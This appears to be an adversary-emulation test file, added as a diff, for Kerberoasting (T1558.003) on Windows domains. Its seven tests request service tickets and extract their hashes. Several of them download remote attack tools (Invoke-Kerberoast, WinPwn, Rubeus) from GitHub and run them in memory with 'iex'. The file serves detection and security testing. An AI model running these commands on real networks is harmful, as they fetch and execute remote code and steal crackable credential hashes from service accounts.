@@ -1,0 +1,108 @@
+technique_id: T1558.003
+name: 'Steal or Forge Kerberos Tickets: Kerberoasting'
+platform: windows
+tests:
+- name: Request for service tickets
+  description: "This test uses the Powershell Empire Module: Invoke-Kerberoast.ps1\n\
+    The following are further sources and credits for this attack:\n[Kerberoasting\
+    \ Without Mimikatz source] (https://www.harmj0y.net/blog/powershell/kerberoasting-without-mimikatz/)\n\
+    [Invoke-Kerberoast source] (https://powersploit.readthedocs.io/en/latest/Recon/Invoke-Kerberoast/)\n\
+    when executed successfully , the test displays available services with their hashes.\
+    \ \nIf the testing domain doesn't have any service principal name configured,\
+    \ there is no output"
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    iex(iwr https://raw.githubusercontent.com/EmpireProject/Empire/08cbd274bef78243d7a8ed6443b8364acd1fc48b/data/module_source/credentials/Invoke-Kerberoast.ps1
+    -UseBasicParsing)
+
+    Invoke-Kerberoast | fl
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Rubeus kerberoast
+  description: 'Information on the Rubeus tool and it''s creators found here: https://github.com/GhostPack/Rubeus#asreproast
+
+    This build targets .NET 4.5.  If targeting a different version you will need to
+    compile Rubeus'
+  command: 'klist purge
+
+    cmd.exe /c "#{local_folder}\#{local_executable}" kerberoast #{flags} /outfile:"#{local_folder}\#{out_file}"
+
+    '
+  cleanup: 'Remove-Item "#{local_folder}\#{out_file}" -ErrorAction Ignore
+
+    '
+  input_arguments:
+    local_folder:
+      description: Local path of Rubeus executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads
+    local_executable:
+      description: name of the rubeus executable
+      type: string
+      default: rubeus.exe
+    out_file:
+      description: file where command results are stored
+      type: string
+      default: rubeus_output.txt
+    rubeus_url:
+      description: URL of Rubeus executable
+      type: url
+      default: https://github.com/morgansec/Rubeus/raw/de21c6607e9a07182a2d2eea20bb67a22d3fbf95/Rubeus/bin/Debug/Rubeus45.exe
+    flags:
+      description: command flags you would like to run (optional and blank by default)
+      type: string
+      default: null
+- name: Extract all accounts in use as SPN using setspn
+  description: "The following test will utilize setspn to extract the Service Principal\
+    \ Names. This behavior is typically used during a kerberos or silver ticket attack.\
+    \ \nA successful execution will output all the SPNs for the related domain."
+  command: 'setspn -T #{domain_name} -Q */*
+
+    '
+  cleanup: ''
+  input_arguments:
+    domain_name:
+      description: The Domain Name to lookup against
+      type: string
+      default: '%USERDNSDOMAIN%'
+- name: Request A Single Ticket via PowerShell
+  description: "The following test will utilize native PowerShell Identity modules\
+    \ to query the domain to extract the Service Principal Names for a single computer.\
+    \ This behavior is typically used during a kerberos or silver ticket attack. \n\
+    A successful execution will output the SPNs for the endpoint in question."
+  command: "Add-Type -AssemblyName System.IdentityModel\n$ComputerFQDN=$env:LogonServer.trimStart('\\\
+    ') + \".\" + $env:UserDnsDomain\nNew-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken\
+    \ -ArgumentList \"HTTP/$ComputerFQDN\" \n"
+  cleanup: ''
+  input_arguments: {}
+- name: Request All Tickets via PowerShell
+  description: "The following test will utilize native PowerShell Identity modules\
+    \ to query the domain to extract allthe Service Principal Names. This behavior\
+    \ is typically used during a kerberos or silver ticket attack. \nA successful\
+    \ execution will output the SPNs for the domain in question."
+  command: "Add-Type -AssemblyName System.IdentityModel  \nsetspn.exe -T #{domain_name}\
+    \ -Q */* | Select-String '^CN' -Context 0,1 | % { New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken\
+    \ -ArgumentList $_.Context.PostContext[0].Trim() }  \n"
+  cleanup: ''
+  input_arguments:
+    domain_name:
+      description: The Domain Name to lookup against
+      type: string
+      default: '%USERDNSDOMAIN%'
+- name: WinPwn - Kerberoasting
+  description: Kerberoasting technique via function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    Kerberoasting -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - PowerSharpPack - Kerberoasting Using Rubeus
+  description: PowerSharpPack - Kerberoasting Using Rubeus technique via function
+    of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Rubeus.ps1'')
+
+    Invoke-Rubeus -Command "kerberoast /format:hashcat /nowrap"'
+  cleanup: ''
+  input_arguments: {}
